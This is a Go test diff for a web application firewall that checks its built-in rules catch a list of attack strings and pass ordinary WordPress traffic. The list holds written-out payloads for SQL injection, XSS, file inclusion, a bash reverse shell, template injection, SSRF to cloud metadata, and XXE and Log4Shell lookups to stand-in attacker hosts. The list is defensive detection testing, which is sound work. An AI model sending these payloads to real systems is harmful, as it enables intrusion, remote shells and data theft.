@@ -6,12 +6,14 @@ import (
 	"net/http"
 	"net/http/httptest"
 	"path/filepath"
+	"regexp"
 	"strings"
 	"sync/atomic"
 	"testing"
 	"time"
 
 	"github.com/waffer/waffer"
+	"github.com/waffer/waffer/internal/agent"
 	"github.com/waffer/waffer/internal/shared"
 )
 
@@ -454,5 +456,102 @@ func TestProductionGuardrailsBudgetKillSwitchAndAuditChain(t *testing.T) {
 	logs, valid, err := store.ListAuditLogs(50)
 	if err != nil || !valid || len(logs) < 2 {
 		t.Fatalf("expected valid audit chain with >=2 entries, got valid=%v len=%d err=%v", valid, len(logs), err)
+	}
+}
+
+func TestBuiltinPayloadsAllTheThingsRules(t *testing.T) {
+	tmp := t.TempDir()
+	store, err := NewStore(filepath.Join(tmp, "patt.db"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer store.Close()
+
+	rules, err := store.ListRules("*", false)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(rules) < 13 {
+		t.Fatalf("expected >=13 generalized builtin rules, got %d", len(rules))
+	}
+	for _, r := range rules {
+		if r.IsRegex {
+			if _, err := regexp.Compile(r.Pattern); err != nil {
+				t.Fatalf("invalid RE2 regex for rule %s: %v", r.ID, err)
+			}
+		}
+	}
+
+	eng := agent.NewRuleEngine()
+	eng.UpdateRules("h_patt", rules)
+
+	attacks := []struct {
+		name   string
+		path   string
+		query  string
+		body   string
+		header string
+		ua     string
+		want   string
+	}{
+		{"SQLi union comment", "/items", "id=1 UNION/**/ALL SELECT 1,2", "", "", "Mozilla/5.0", "sqli"},
+		{"SQLi pg_sleep", "/items", "id=1;SELECT pg_sleep(5)--", "", "", "Mozilla/5.0", "sqli"},
+		{"SQLi auth bypass", "/login", "", "user=' OR '1'='1' --&pass=x", "", "Mozilla/5.0", "sqli"},
+		{"XSS svg slash", "/search", "q=<sVg/oNloAd=alert(1)//>", "", "", "Mozilla/5.0", "xss"},
+		{"XSS marquee", "/search", "q=<marquee onstart=confirm(1)>", "", "", "Mozilla/5.0", "xss"},
+		{"XSS data uri", "/go", "next=data:text/html,<script>alert(1)</script>", "", "", "Mozilla/5.0", "xss"},
+		{"LFI encoded", "/dl", "file=/%2e%2e/%2e%2e/etc/passwd", "", "", "Mozilla/5.0", "lfi"},
+		{"LFI php filter", "/view", "page=php://filter/convert.base64-encode/resource=config", "", "", "Mozilla/5.0", "lfi"},
+		{"RCE IFS", "/ping", "host=127.0.0.1;cat${IFS}/var/log/syslog", "", "", "Mozilla/5.0", "rce"},
+		{"RCE revshell", "/run", "", "cmd=bash -i >& /dev/tcp/10.0.0.1/4444 0>&1", "", "Mozilla/5.0", "rce"},
+		{"SSTI Jinja2", "/greet", "name={{''.__class__.__mro__[1].__subclasses__()}}", "", "", "Mozilla/5.0", "ssti"},
+		{"SSTI SpEL", "/calc", "q=${T(java.lang.Runtime).getRuntime().exec('id')}", "", "", "Mozilla/5.0", "ssti"},
+		{"SSTI Polyglot", "/q", "name=${{<%[%'\"]}}\\", "", "", "Mozilla/5.0", "ssti"},
+		{"SSRF Metadata", "/fetch", "url=http://169.254.169.254/latest/meta-data/", "", "", "Mozilla/5.0", "ssrf"},
+		{"SSRF Gopher", "/fetch", "url=gopher://127.0.0.1:6379/_INFO", "", "", "Mozilla/5.0", "ssrf"},
+		{"SSRF Loopback", "/webhook", "", `{"callback":"http://127.0.0.1:22/"}`, "", "Mozilla/5.0", "ssrf"},
+		{"XXE ENTITY", "/xml", "", `<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://evil.example/xxe.dtd">]>`, "", "Mozilla/5.0", "xxe"},
+		{"XSLT PHP", "/xsl", "", `<xsl:value-of select="system-property('xsl:vendor')"/>`, "", "Mozilla/5.0", "xxe"},
+		{"NoSQL Mongo", "/api/login", "", `{"username":{"$ne":""},"password":{"$gt":""}}`, "", "Mozilla/5.0", "nosql"},
+		{"Prototype Pollution", "/api/prefs", "", `{"__proto__":{"isAdmin":true}}`, "", "Mozilla/5.0", "prototype_pollution"},
+		{"Java Deser", "/rpc", "", `payload=rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA==`, "", "Mozilla/5.0", "prototype_pollution"},
+		{"PHP Object Inj", "/session", "data=O:4:\"User\":1:{s:4:\"role\";s:5:\"admin\";}", "", "", "Mozilla/5.0", "prototype_pollution"},
+		{"CRLF Split", "/r", "next=/ok%0d%0aSet-Cookie:admin=1", "", "", "Mozilla/5.0", "crlf_ldap"},
+		{"Log4Shell", "/", "", "", "X-Api-Version: ${jndi:ldap://evil.tld/a}", "Mozilla/5.0", "crlf_ldap"},
+		{"LDAP Inj", "/users", "uid=*)(|(uid=*", "", "", "Mozilla/5.0", "crlf_ldap"},
+		{"Sensitive Env", "/.env.production", "", "", "", "Mozilla/5.0", "scanner"},
+		{"Actuator Heapdump", "/actuator/heapdump", "", "", "", "Mozilla/5.0", "scanner"},
+		{"Upload Double Ext", "/wp-content/uploads/2026/evil.php.jpg", "", "", "", "Mozilla/5.0", "webshell_probe"},
+		{"Scanner UA", "/", "s=hello", "", "", "sqlmap/1.8.2", "scanner"},
+	}
+	for _, a := range attacks {
+		matched, ok := eng.Match(a.path, a.query, a.body, a.header, a.ua, "203.0.113.50")
+		if !ok || matched.Category != a.want {
+			t.Fatalf("attack %q (%s): expected match category %s, got ok=%v matched=%+v", a.name, a.query+a.path+a.body, a.want, ok, matched)
+		}
+	}
+
+	// Clean traffic corpus including a tech/security blog (must produce ZERO false positives!)
+	clean := []struct {
+		name   string
+		path   string
+		query  string
+		body   string
+		header string
+		ua     string
+	}{
+		{"WP search Indo", "/", "s=cara mengamankan server linux dengan nginx", "", "Host: blog.cawantua.id", "Mozilla/5.0"},
+		{"WP blog topic mentions sqlmap", "/", "s=tutorial sqlmap dan xss untuk pemula", "", "Host: blog.cawantua.id", "Mozilla/5.0"},
+		{"WP comment prose", "/wp-comments-post.php", "", "comment=Artikelnya mantap, it's #1! Saya pakai `docker compose up` di localhost.", "Host: 127.0.0.1:8080", "Mozilla/5.0"},
+		{"WP login", "/wp-login.php", "", "log=admin&pwd=Strong!Password#2026&wp-submit=Log+In", "Content-Type: application/x-www-form-urlencoded", "Mozilla/5.0"},
+		{"WP ajax", "/wp-admin/admin-ajax.php", "action=heartbeat", "action=heartbeat&_nonce=a1b2c3d4", "", "Mozilla/5.0"},
+		{"Rich HTML safe", "/wp-json/wp/v2/posts", "", `{"title":"Hello","content":"<p>Selamat datang! <a href=\"https://example.com\">Link</a></p>"}`, "", "Mozilla/5.0"},
+		{"Healthcheck", "/api/health", "", `{"status":"ok","redirect_uri":"https://example.com/callback"}`, "Referer: http://127.0.0.1:9090/", "HealthChecker/1.0"},
+		{"ACME challenge", "/.well-known/acme-challenge/token123", "", "", "", "Certbot/2.0"},
+	}
+	for _, c := range clean {
+		if matched, ok := eng.Match(c.path, c.query, c.body, c.header, c.ua, "198.51.100.10"); ok {
+			t.Fatalf("clean sample %q triggered false positive rule %s (%s): %q", c.name, matched.ID, matched.Category, matched.Pattern)
+		}
 	}
 }
